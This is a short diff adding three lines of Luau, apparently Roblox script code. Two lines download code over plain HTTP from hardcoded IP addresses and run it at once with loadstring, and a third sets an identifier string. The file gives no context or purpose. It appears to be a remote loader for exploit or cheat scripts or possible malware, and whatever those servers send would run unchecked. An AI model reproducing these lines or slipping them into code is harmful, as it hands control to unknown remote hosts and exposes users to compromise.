@@ -1,0 +1,3 @@
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/visual.luau"))()
+ID="606038ae-7fad-4975-85f9-964eee057a32";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
